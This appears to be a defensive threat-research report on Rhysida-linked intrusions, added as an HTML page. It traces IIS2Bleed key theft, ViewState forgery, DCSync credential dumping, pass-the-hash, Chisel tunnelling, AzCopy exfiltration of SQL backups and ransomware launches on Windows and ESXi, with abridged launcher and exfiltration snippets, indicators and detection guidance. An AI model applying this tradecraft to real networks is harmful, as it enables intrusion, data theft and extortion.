@@ -1,0 +1,389 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Rhysida-Linked Activity: Mass IIS Targeting, Data Theft and Ransomware Deployment · Chicken0248</title>
+<meta name="description" content="The threat actor used the same staging server for mass IIS2Bleed scanning and Rhysida deployment on VMware ESXi.">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="Chicken0248">
+<meta property="og:url" content="https://chicken0248.fyi/reports/rhysida-activity/">
+<meta property="og:title" content="Rhysida-Linked Activity: Mass IIS Targeting, Data Theft and Ransomware Deployment">
+<meta property="og:description" content="The threat actor used the same staging server for mass IIS2Bleed scanning and Rhysida deployment on VMware ESXi.">
+<meta property="og:image" content="https://chicken0248.fyi/assets/reports/rhysida-activity/cover.png">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:site" content="@Chicken_0248">
+<meta name="twitter:title" content="Rhysida-Linked Activity: Mass IIS Targeting, Data Theft and Ransomware Deployment">
+<meta name="twitter:description" content="The threat actor used the same staging server for mass IIS2Bleed scanning and Rhysida deployment on VMware ESXi.">
+<meta name="twitter:image" content="https://chicken0248.fyi/assets/reports/rhysida-activity/cover.png">
+<link rel="canonical" href="https://chicken0248.fyi/reports/rhysida-activity/">
+<link rel="icon" href="/chicken0248.png" type="image/png">
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "Rhysida-Linked Activity: Mass IIS Targeting, Data Theft and Ransomware Deployment",
+  "description": "The threat actor used the same staging server for mass IIS2Bleed scanning and Rhysida deployment on VMware ESXi.",
+  "image": "https://chicken0248.fyi/assets/reports/rhysida-activity/cover.png",
+  "mainEntityOfPage": "https://chicken0248.fyi/reports/rhysida-activity/",
+  "datePublished": "2027-01-04",
+  "author": {
+    "@type": "Person",
+    "name": "Warawut Manosong"
+  }
+}
+</script>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700&amp;family=JetBrains+Mono:wght@500;700&amp;display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/assets/css/site.css">
+<script src="/assets/js/site.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<div class="progress" aria-hidden="true"></div>
+<header class="dark hero-band">
+  <div class="glow glow-article" aria-hidden="true"></div>
+  <div class="wrap">
+    <header class="site-header">
+      <a class="brand" href="/">Chicken0248<span>.</span></a>
+      <div class="header-right">
+        <nav class="navlinks" aria-label="Main"><a href="/reports/index.html" aria-current="page">Reports</a><a href="/research/index.html">Research</a><a href="/reviews/index.html">Reviews</a><a href="/#labs">Labs</a><a href="/#certifications">Certifications</a></nav>
+        <a class="btn btn-ink" href="mailto:mr.warawut@chicken0248.fyi">Contact</a>
+        <details class="menu">
+          <summary class="icon-btn" aria-label="Menu"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M3 6h18v2H3zm0 5h18v2H3zm0 5h18v2H3z"/></svg></summary>
+          <nav class="menu-panel" aria-label="Main (mobile)"><a href="/reports/index.html">Reports</a><a href="/research/index.html">Research</a><a href="/reviews/index.html">Reviews</a><a href="/#labs">Labs</a><a href="/#certifications">Certifications</a></nav>
+        </details>
+      </div>
+    </header>
+    <div class="art-hero">
+      <nav class="crumbs" aria-label="Breadcrumb"><a href="/">Home</a> / <a href="/reports/index.html">Reports</a> / <span aria-current="page">Rhysida-Linked Activity</span></nav>
+      <div class="kind"><span class="pill pill-ink">THREAT RESEARCH</span><span class="pill pill-dark">Ransomware</span><span class="pill pill-tlp">TLP:CLEAR</span></div>
+      <h1>Rhysida-Linked Activity: Mass IIS Targeting, Data Theft and Ransomware Deployment</h1>
+      <p class="dek">The threat actor used the same staging server for mass IIS2Bleed scanning and Rhysida deployment on VMware ESXi.</p>
+      <div class="art-meta"><span><b>January 4, 2027</b></span><span>12 min read</span><span>Warawut Manosong (Chicken0248)</span></div>
+      <dl class="facts facts-dark">
+        <div><dt>Platform</dt><dd>Ransomware</dd></div>
+        <div><dt>Date of report</dt><dd>January 4, 2027</dd></div>
+        <div><dt>Prepared by</dt><dd>Warawut Manosong (Chicken0248)</dd></div>
+        <div><dt>Classification</dt><dd>TLP:CLEAR</dd></div>
+      </dl>
+    </div>
+  </div>
+</header>
+<main id="main">
+<div class="cover-band"><div class="wrap"><figure class="cover"><img src="/assets/reports/rhysida-activity/cover.png" alt="Rhysida threat report cover" width="1600" height="900"></figure></div></div>
+<div class="wrap">
+  <div class="art-body">
+    <article class="prose">
+<details class="toc-mobile"><summary>On this page</summary><ol>
+  <li><a href="#case-summary">Case Summary</a></li>
+  <li><a href="#initial-access">Initial Access</a></li>
+  <li><a href="#execution">Execution</a></li>
+  <li><a href="#credential-access">Credential Access</a></li>
+  <li><a href="#command-and-control">Command and Control</a></li>
+  <li><a href="#exfiltration">Exfiltration</a></li>
+  <li><a href="#impact">Impact</a></li>
+  <li><a href="#indicators">Indicators</a></li>
+  <li><a href="#detections">Detections</a></li>
+  <li><a href="#appendix-attack">MITRE ATT&amp;CK</a></li>
+  <li><a href="#scope">Scope</a></li>
+</ol></details>
+<aside class="takeaways" aria-labelledby="kt"><p class="lbl" id="kt">Key takeaways</p>
+<ul>
+<li>The threat actor ran a mass scan of internet-facing IIS servers for IIS2Bleed (CVE-2026-145705).</li>
+<li>The threat actor used the recovered ASP.NET keys to prepare ViewState deserialization attacks.</li>
+<li>The threat actor used DCSync to extract domain password hashes. A separate dump contained Kerberos keys for user and computer accounts.</li>
+<li>The threat actor used AzCopy to exfiltrate SQL Server backups to Azure Blob Storage.</li>
+<li>The threat actor ran a PowerShell encryptor on Windows and deployed two Rhysida builds on VMware ESXi.</li>
+</ul>
+</aside>
+
+<section id="case-summary" aria-labelledby="case-summary-h">
+<h2 id="case-summary-h"><span class="num">01</span>Case Summary</h2>
+<p>The threat actor ran a mass scan of internet-facing Microsoft IIS servers for IIS2Bleed (CVE-2026-145705). This flaw can expose fragments of server memory, including secret keys used by ASP.NET websites. The scanner looked for those keys in the data that came back from each server.</p>
+<p>The threat actor collected ASP.NET machine keys and prepared ViewState deserialization attacks against the affected web applications. The same staging server held the tools for extracting the keys and deploying Rhysida ransomware on VMware ESXi.</p>
+<p>The staging server held records from several intrusions. I found domain password hashes and Kerberos keys alongside logs from Chisel, a tunnelling tool the threat actor used to reach services through a remote connection. In one network, the threat actor made fresh backups of SQL Server databases and used AzCopy to exfiltrate the backups to Azure Blob Storage.</p>
+<p>The threat actor deployed ransomware on both Windows and VMware ESXi. A PowerShell transcript captured the Windows encryptor starting work on a file. On ESXi, the threat actor launched the locker against the datastores holding the virtual disks. The threat actor also prepared scripts to delete backups and power off virtual machines.</p>
+<figure id="operation-diagram"><a href="/assets/reports/rhysida-activity/attack-chain.svg" target="_blank" rel="noopener"><img src="/assets/reports/rhysida-activity/attack-chain.svg" alt="IIS2Bleed key recovery and ViewState preparation, with inferred links to network access, credential theft, Azure exfiltration and ransomware." width="1040" height="692" loading="lazy"></a><figcaption><b>Figure 1.</b> The threat actor recovered ASP.NET keys and prepared forged ViewState data. Dashed arrows show possible connections between activities recorded across several intrusions. <a href="/assets/reports/rhysida-activity/attack-chain.svg" target="_blank" rel="noopener">View full size</a></figcaption></figure>
+</section>
+
+<section id="initial-access" aria-labelledby="initial-access-h">
+<h2 id="initial-access-h"><span class="num">02</span>Initial Access</h2>
+<p>The threat actor scanned public IIS servers for <a href="https://kudelskisecurity.com/research/iis2bleed">IIS2Bleed</a> (CVE-2026-145705). A flaw in the Windows HTTP driver can cause the server to return pieces of its memory along with the requested file. The scanner searched those pieces for fragments of ASP.NET configuration files.</p>
+<p>The threat actor then used a second tool to extract ASP.NET validation keys from the leaked data. The tool recovered key values for 22 IP addresses.</p>
+<figure><pre class="has-copy"><span class="code-label">IIS scan result (abridged)</span><code>&quot;ip&quot;: &quot;&lt;server&gt;&quot;, &quot;alpn&quot;: &quot;h2&quot;, &quot;home&quot;: 200,
+...
+&quot;marks&quot;: [&quot;machineKey&quot;, &quot;connectionString&quot;, &quot;validationKey&quot;,
+          &quot;decryptionKey&quot;, &quot;&lt;add name&quot;]</code></pre><figcaption>The scanner listed the setting names it found under <code>marks</code>. The key values are omitted.</figcaption></figure>
+<p>ASP.NET Web Forms stores page data in a hidden form field called <code>__VIEWSTATE</code>. When the browser submits the form, the application checks that nobody has altered the data before it reads it back. The threat actor used the recovered validation keys to prepare forged ViewState data that could pass this check. The aim was to run code on the web server when ASP.NET deserialized the data.</p>
+</section>
+
+<section id="execution" aria-labelledby="execution-h">
+<h2 id="execution-h"><span class="num">03</span>Execution</h2>
+<p>On Windows, the threat actor ran the encryptor directly in PowerShell. The script, <code>OBF.ps1</code>, contains the file encryption routine and the name of the Rhysida ransom note, <code>CriticalBreachDetected.pdf</code>. I found the same note name in two scripts the threat actor wrote to check the results of the deployment.</p>
+<p>The threat actor used a Windows account’s NT hash to authenticate remotely, a technique known as pass-the-hash. The deployment script used SMB to copy the encryptor and a launcher called <code>run_obf2.ps1</code> to <code>C:\Windows\Temp</code>. It then used Windows Management Instrumentation (WMI) to start the launcher.</p>
+<p>Before starting the encryptor, the launcher used <code>Start-Transcript</code> to log PowerShell commands and console output to <code>C:\Windows\Temp\obf_log.txt</code>. The launcher then closed the transcript with <code>Stop-Transcript</code> and tried to delete both PowerShell scripts. The cleanup commands left the transcript on disk.</p>
+<figure><pre class="has-copy"><span class="code-label">Windows launcher (abridged)</span><code>Start-Transcript -Path 'C:\Windows\Temp\obf_log.txt' -Force | Out-Null
+...
+foreach ($p in $args) {
+    try { &amp; 'C:\Windows\Temp\OBF.ps1' $p } catch { ... }
+...
+Stop-Transcript | Out-Null</code></pre><figcaption>The launcher passes each argument to the encryptor separately and records the session in <code>obf_log.txt</code>.</figcaption></figure>
+<p>The encryptor checked individual drive letters. For 21 of them, <code>Get-PSDrive</code> reported that no drive with that name existed in the PowerShell session. These were drive lookup errors, not failed attempts to encrypt files.</p>
+<figure><pre class="has-copy"><span class="code-label">PowerShell transcript (redacted)</span><code>PS&gt;TerminatingError(Get-PSDrive): &quot;&lt;error message&gt;&quot;
+...
+Start processing file &lt;path&gt;
+JOBS remaining:  1
+JOBS remaining:  1
+JOBS remaining:  1
+JOBS remaining:  1</code></pre><figcaption>The last five status messages from the Windows host. The transcript covers 48 seconds of the PowerShell session.</figcaption></figure>
+<p>The encryptor continued and logged the path of a file it had started processing. The transcript ends with one job outstanding. It doesn’t say whether the file was encrypted.</p>
+</section>
+
+<section id="credential-access" aria-labelledby="credential-access-h">
+<h2 id="credential-access-h"><span class="num">04</span>Credential Access</h2>
+<p>The threat actor used DCSync to pull account data directly from a domain controller. The dump log names DRSUAPI, the interface Windows uses for directory replication. The account records immediately below that line contained NT password hashes.</p>
+<figure><pre class="has-copy"><span class="code-label">DCSync output</span><code>[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets</code></pre><figcaption>The tool recorded the replication method before writing the domain account names and password hashes. Account records omitted.</figcaption></figure>
+<p>The second dump came from <code>NTDS.dit</code>, the Active Directory database. The tool read the hashes from the database and then extracted Kerberos keys. I found both AES-128 and AES-256 keys for user and computer accounts that also appeared in the password hash output.</p>
+<figure><pre class="has-copy"><span class="code-label">Active Directory database dump (abridged)</span><code>[*] Reading and decrypting hashes from NTDS.dit
+...
+[*] Kerberos keys from NTDS.dit
+...
+[*] Cleaning up...</code></pre><figcaption>The two sets of account records appeared in the same run. Hashes and keys omitted.</figcaption></figure>
+<p>The threat actor used pass-the-hash during the Windows deployment. The script authenticated over SMB and WMI with an NT hash instead of the account’s plaintext password.</p>
+</section>
+
+<section id="command-and-control" aria-labelledby="command-and-control-h">
+<h2 id="command-and-control-h"><span class="num">05</span>Command and Control</h2>
+<p>The threat actor used Chisel to tunnel traffic from the staging server into the victim’s network. The Chisel client initiated the connection from inside the network, so the Windows services didn’t have to be exposed to the internet.</p>
+<p>In one session, the threat actor set up three port forwards to the same internal host. The destination ports correspond to Windows file sharing (SMB), Remote Desktop (RDP) and Windows Remote Management (WinRM).</p>
+<figure><pre class="has-copy"><span class="code-label">Chisel server log (abridged)</span><code>&lt;time&gt; server: session#&lt;id&gt;: tun: proxy#R:&lt;bind&gt;:&lt;port A&gt;=&gt;&lt;host&gt;:445: Listening
+...
+&lt;time&gt; server: session#&lt;id&gt;: tun: proxy#R:&lt;bind&gt;:&lt;port B&gt;=&gt;&lt;host&gt;:3389: Listening
+&lt;time&gt; server: session#&lt;id&gt;: tun: proxy#R:&lt;bind&gt;:&lt;port C&gt;=&gt;&lt;host&gt;:5985: Listening</code></pre><figcaption>All three entries share a session ID and destination address. The original destination ports are shown.</figcaption></figure>
+<p>Other sessions opened a SOCKS proxy instead of forwarding traffic to a fixed destination. This let the threat actor choose the internal host and service when connecting. The <code>Listening</code> entries confirm that Chisel opened the ports, not that a Windows account logged in.</p>
+</section>
+
+<section id="exfiltration" aria-labelledby="exfiltration-h">
+<h2 id="exfiltration-h"><span class="num">06</span>Exfiltration</h2>
+<p>The threat actor used PowerShell to run SQL Server’s <code>BACKUP DATABASE</code> command, then used AzCopy to exfiltrate the resulting <code>.bak</code> files to Azure Blob Storage.</p>
+<figure><pre class="has-copy"><span class="code-label">SQL backup and upload log (abridged)</span><code>BAK OK &lt;database A&gt; &lt;bytes&gt;
+Final Job Status: Completed
+UP RC=0 &lt;database A&gt;
+...
+BAK OK &lt;database B&gt; &lt;bytes&gt;
+Final Job Status: Completed
+UP RC=0 &lt;database B&gt;</code></pre><figcaption>The same database name appears in the backup result and the upload result. Names and sizes replaced.</figcaption></figure>
+<p>The threat actor successfully exfiltrated backups of three databases. The PowerShell script was set to delete each local backup after the transfer.</p>
+<p>The threat actor also exfiltrated files from an existing SQL Server backup directory. For several other jobs, the threat actor selected the root of a Windows drive as the source. AzCopy copied files from subdirectories as well, skipping files already present in Azure Blob Storage.</p>
+<figure><pre class="has-copy"><span class="code-label">Directory upload script (abridged)</span><code>&amp; $az copy $p[0] $dst --recursive --overwrite=false --log-level=ERROR 2&gt;&amp;1 | ...</code></pre><figcaption>The destination variable contained the Azure storage URL and an access token.</figcaption></figure>
+<p>The job logs also show successful runs for backup and archive folders. Separate source lists included home and public folders, but the lists alone don’t show which files left those folders.</p>
+</section>
+
+<section id="impact" aria-labelledby="impact-h">
+<h2 id="impact-h"><span class="num">07</span>Impact</h2>
+<p>The threat actor launched Rhysida directly on VMware ESXi hosts. The locker targeted <code>/vmfs/volumes</code>, where ESXi mounts the datastores that hold virtual disks and configuration files. From a single host, the threat actor could encrypt the disks of several virtual machines without logging in to each guest operating system.</p>
+<p>The threat actor used two builds of the locker, named <code>55</code> and <code>67</code>. The deployment script copied the selected build to <code>/tmp</code> over SCP, started it over SSH and recorded the process ID returned by the host.</p>
+<figure id="deployment-diagram"><a href="/assets/reports/rhysida-activity/workshop-diagram.svg" target="_blank" rel="noopener"><img src="/assets/reports/rhysida-activity/workshop-diagram.svg" alt="One staging server with separate Windows and ESXi ransomware deployment paths." width="992" height="507" loading="lazy"></a><figcaption><b>Figure 2.</b> The threat actor transferred the Windows scripts over SMB and launched PowerShell through WMI. On ESXi, the threat actor used SCP to transfer the locker and SSH to start it. <a href="/assets/reports/rhysida-activity/workshop-diagram.svg" target="_blank" rel="noopener">View full size</a></figcaption></figure>
+<figure><pre class="has-copy"><span class="code-label">ESXi deployment log (abridged)</span><code>UPLOAD &lt;host A&gt; 67 ok=1 cfg=&lt;path&gt;
+LAUNCH &lt;host A&gt; 67 cfg=&lt;path&gt; PID=&lt;process ID&gt;
+...
+UPLOAD &lt;host B&gt; 55 ok=1 cfg=&lt;path&gt;
+LAUNCH &lt;host B&gt; 55 cfg=&lt;path&gt; PID=&lt;process ID&gt;</code></pre><figcaption>Two ESXi hosts returned process IDs for different builds of the locker.</figcaption></figure>
+<p>Some uploads failed and the script skipped those hosts. Where the locker started, the script moved on without waiting for it to finish. The log confirms deployment but doesn’t show which virtual disks were encrypted.</p>
+<p>In a <a href="https://www.fortinet.com/content/dam/fortinet/assets/threat-reports/rhysida-ransomware-intrusion.pdf">separate Rhysida intrusion investigated by Fortinet</a>, the locker encrypted multiple virtual machines on ESXi hosts.</p>
+<p>The threat actor also targeted the backups. An inventory of the network storage listed <code>.bak</code> files, attached USB drives and Hyper Backup records. The threat actor prepared one script to delete two directories on a Windows backup server and another to power off running virtual machines through vCenter.</p>
+<h3 id="ransomware-capabilities">Ransomware Capabilities</h3>
+<p>On Windows, <code>OBF.ps1</code> appends <code>.rhysida</code> to the original filename. For example, <code>invoice.xlsx</code> becomes <code>invoice.xlsx.rhysida</code>. The script renames the file before it writes any encrypted data, so the extension alone doesn’t prove that encryption finished.</p>
+<p>The script searches subdirectories and skips folders such as the Recycle Bin and <code>Boot</code>. It also excludes files by name and extension, including the ransom note and files ending in <code>.bat</code>, <code>.cab</code> or <code>.cmd</code>.</p>
+<p>The script encrypts large files in sections. In a 100 MiB file, it would encrypt four 1 MiB blocks starting at 0, 25, 50 and 75 MiB. That leaves 96 MiB untouched but can still make the file unusable. <a href="https://www.gendigital.com/blog/insights/research/rhysida-ransomware-technical-analysis">Gen Digital documented a similar pattern</a> in a compiled Windows version of Rhysida.</p>
+<p>On ESXi, both <code>55</code> and <code>67</code> can encrypt files without changing their names. When renaming is enabled, both builds append <code>.rhysida</code> and try to restore the original name if they can’t open the renamed file. A search for <code>*.rhysida</code> alone can miss affected virtual disks.</p>
+<h3>Ransom Note</h3>
+<p>Both ESXi builds contain <code>Rhysida-0.3</code>, the same two Tor addresses and the ransom note name <code>CriticalBreachDetected</code>. On Windows, <code>OBF.ps1</code> writes <code>CriticalBreachDetected.pdf</code> to each directory it processes. I recovered the PDF from a byte array embedded in the script.</p>
+<p>The note tells employees that the IT department scheduled a penetration test. In the same document, the threat actor warns management of financial and reputational damage.</p>
+<figure id="ransom-note"><a href="/assets/reports/rhysida-activity/rhysida-note-redacted.png" target="_blank" rel="noopener"><img src="/assets/reports/rhysida-activity/rhysida-note-redacted.png" alt="Rhysida ransom note with the contact details and access code removed" width="460" height="651" loading="lazy"></a><figcaption><b>Figure 3.</b> <code>CriticalBreachDetected.pdf</code> as embedded in the Windows encryptor. Contact details and the access code have been redacted. <a href="/assets/reports/rhysida-activity/rhysida-note-redacted.png" target="_blank" rel="noopener">View full size</a></figcaption></figure>
+</section>
+
+<section id="indicators" aria-labelledby="indicators-h">
+<h2 id="indicators-h"><span class="num">08</span>Indicators</h2>
+<h3>Network</h3>
+<div class="table-wrap"><table class="indicator-table">
+<thead>
+<tr>
+<th>Indicator</th>
+<th>Port</th>
+<th>Role</th>
+<th>Evidence</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>authboustuppercloud[.]com</code></td>
+<td data-label="Port">TCP 443</td>
+<td data-label="Role">Download server</td>
+<td>Two PowerShell scripts reference this address. I couldn’t verify that the download succeeded.</td>
+</tr>
+</tbody>
+</table></div>
+<h3>Host Artifacts</h3>
+<div class="table-wrap"><table class="indicator-table">
+<thead>
+<tr>
+<th>Path</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>C:\Windows\Temp\run_obf2.ps1</code></td>
+<td>Starts the PowerShell transcript and calls the encryptor.</td>
+</tr>
+<tr>
+<td><code>C:\Windows\Temp\OBF.ps1</code></td>
+<td>Runs once for each argument supplied to the first script.</td>
+</tr>
+<tr>
+<td><code>C:\Windows\Temp\obf_log.txt</code></td>
+<td>Records the PowerShell session. The cleanup commands target the two scripts.</td>
+</tr>
+<tr>
+<td><code>*.rhysida</code></td>
+<td>Filename suffix used by the Windows encryptor and optionally by both ESXi builds.</td>
+</tr>
+<tr>
+<td><code>CriticalBreachDetected.pdf</code></td>
+<td>Ransom note filename embedded in the Windows encryptor. The ESXi builds contain the same name without the extension.</td>
+</tr>
+</tbody>
+</table></div>
+<h3>File Indicators</h3>
+<div class="table-wrap"><table class="indicator-table">
+<thead>
+<tr>
+<th>File</th>
+<th>SHA-256</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Windows encryptor <code>OBF.ps1</code></td>
+<td data-label="SHA-256"><code>a9183f0c605fe54a53e894022b6aa2d8eda0daa00786f68e656e10b279ad59cf</code></td>
+</tr>
+<tr>
+<td>ESXi locker <code>55</code></td>
+<td data-label="SHA-256"><code>83061ae62ba525d9668c33c1244d21bf2b29495462a5f7cf770f0b97d6234790</code></td>
+</tr>
+<tr>
+<td>ESXi locker <code>67</code></td>
+<td data-label="SHA-256"><code>b57f79e535127fb7ada124d8ac299acb086d2d7e8980686753e4e4fb8159299b</code></td>
+</tr>
+</tbody>
+</table></div>
+</section>
+
+<section id="detections" aria-labelledby="detections-h">
+<h2 id="detections-h"><span class="num">09</span>Detections</h2>
+<h3>Investigate IIS2Bleed exposure</h3>
+<p>Check whether the server was vulnerable during the suspected exposure window. Review HTTP/2 traffic and any unusual application activity that followed. IIS2Bleed can disclose memory without starting a process, so a clean process tree doesn’t rule out key exposure.</p>
+<p><strong>Source:</strong> IIS access logs, Windows Security 4688 and Sysmon 1.</p>
+<h3>Recover the Windows transcript</h3>
+<p>Look for <code>obf_log.txt</code> even if both PowerShell scripts are gone. Use the start time and process ID in its header to find the parent process and the account that started it.</p>
+<p><strong>Source:</strong> Windows Security 4688, Sysmon 1 and 11, PowerShell Operational 4104 where script block logging is enabled.</p>
+<h3>Find the source of a replication request</h3>
+<p>On a domain controller, look for event 4662 with the Replicating Directory Changes All right. Match its subject logon ID to event 4624 on the same controller. Check whether the connection came from another domain controller or an approved synchronisation server.</p>
+<p><strong>Source:</strong> Windows Security 4662 and 4624. Event 4662 requires Directory Service Access auditing and an appropriate audit rule.</p>
+<h3>Check for unexpected SQL Server backups</h3>
+<p>Compare backup history in <code>msdb</code> with the usual backup schedule. Look for a new <code>.bak</code> file followed by AzCopy reading the same path. A backup may still appear in SQL Server history after the local copy has been deleted.</p>
+<p>For transfers to an unfamiliar storage account, preserve the AzCopy job logs. Check the completed transfers and byte counts before relying on the exit code. Remove the query string from any storage URL you share because it may contain an access token.</p>
+<p><strong>Source:</strong> SQL Server <code>msdb</code> backup history, AzCopy job logs, proxy logs and process creation events.</p>
+<h3>Check the virtual disks</h3>
+<p>Look for an SSH session followed by a new executable in <code>/tmp</code> running against <code>/vmfs/volumes</code>. Compare its hash with the two builds above. To establish damage, check the virtual disks and datastore writes independently of the launch log.</p>
+<p><strong>Source:</strong> ESXi <code>auth.log</code> and <code>shell.log</code>, vCenter events and datastore telemetry.</p>
+</section>
+
+<section id="appendix-attack" aria-labelledby="appendix-attack-h">
+<h2 id="appendix-attack-h"><span class="num">10</span>MITRE ATT&amp;CK</h2>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Technique</th>
+<th>Activity</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>T1550.002 · Pass the Hash</td>
+<td>The deployment script supplies an NT hash for remote authentication.</td>
+</tr>
+<tr>
+<td>T1047 · Windows Management Instrumentation</td>
+<td>The deployment script starts the PowerShell launcher through WMI.</td>
+</tr>
+<tr>
+<td>T1059.001 · PowerShell</td>
+<td>The transcript records the encryptor starting work on a file.</td>
+</tr>
+<tr>
+<td>T1003.006 · DCSync</td>
+<td>The threat actor retrieved password hashes through directory replication.</td>
+</tr>
+<tr>
+<td>T1003.003 · NTDS</td>
+<td>A separate dump recorded password hashes and Kerberos keys from the Active Directory database.</td>
+</tr>
+<tr>
+<td>T1090 · Proxy</td>
+<td>Chisel opened a reverse SOCKS proxy on the staging server.</td>
+</tr>
+<tr>
+<td>T1567.002 · Exfiltration to Cloud Storage</td>
+<td>The SQL backup log records completed AzCopy transfers to Azure Blob Storage.</td>
+</tr>
+<tr>
+<td>T1490 · Inhibit System Recovery</td>
+<td>A script targeted backup directories for deletion. Execution unconfirmed.</td>
+</tr>
+<tr>
+<td>T1486 · Data Encrypted for Impact</td>
+<td>The threat actor launched the ESXi lockers. The extent of encryption is unknown.</td>
+</tr>
+</tbody>
+</table></div>
+</section>
+
+<section id="scope" aria-labelledby="scope-h">
+<h2 id="scope-h"><span class="num">11</span>Scope</h2>
+<p>I reviewed the staging server’s scripts, logs and ransomware files without running them. I didn’t contact the affected systems or upload any samples. I removed account data, access tokens, identifying details and exact timestamps from the excerpts.</p>
+<p>On January 2, 2027, I searched VirusTotal and the public web for the three SHA-256 hashes listed above. VirusTotal returned “Item not found” for all three, and I found no exact matches in web searches.</p>
+<p>The records cover several networks. The sections describe the threat actor’s methods across those intrusions rather than a timeline for a single victim.</p>
+</section>
+<div class="art-foot"><a class="link-ink" href="/reports/index.html">← All reports</a><a class="link-ink" href="#main">↑ Back to top</a></div>
+<nav class="pager" aria-label="More reports"><a class="prev" href="/reports/crimson-botnet-uncover/index.html"><small>← Older</small><b>Inside Crimson: A DDoS Botnet That Also Spreads the Ladvix File Infector</b></a></nav>
+<div class="author"><img src="/assets/img/face.jpg" alt="" width="56" height="56"><div><b>Warawut Manosong (Chicken0248)</b><p>DFIR analyst, blue team operator and threat hunter.</p></div></div>
+    </article>
+    <aside><nav class="toc" aria-label="On this page"><p class="toc-label">ON THIS PAGE</p><ol>
+  <li><a href="#case-summary"><span>01</span>Case Summary</a></li>
+  <li><a href="#initial-access"><span>02</span>Initial Access</a></li>
+  <li><a href="#execution"><span>03</span>Execution</a></li>
+  <li><a href="#credential-access"><span>04</span>Credential Access</a></li>
+  <li><a href="#command-and-control"><span>05</span>Command and Control</a></li>
+  <li><a href="#exfiltration"><span>06</span>Exfiltration</a></li>
+  <li><a href="#impact"><span>07</span>Impact</a></li>
+  <li><a href="#indicators"><span>08</span>Indicators</a></li>
+  <li><a href="#detections"><span>09</span>Detections</a></li>
+  <li><a href="#appendix-attack"><span>10</span>MITRE ATT&amp;CK</a></li>
+  <li><a href="#scope"><span>11</span>Scope</a></li>
+    </ol></nav></aside>
+  </div>
+</div>
+</main>
+<footer class="site-footer">
+  <div class="wrap">
+    <span>Built by Warawut Manosong</span>
+    <a href="mailto:mr.warawut@chicken0248.fyi">mr.warawut@chicken0248.fyi</a>
+  </div>
+</footer>
+</body>
+</html>
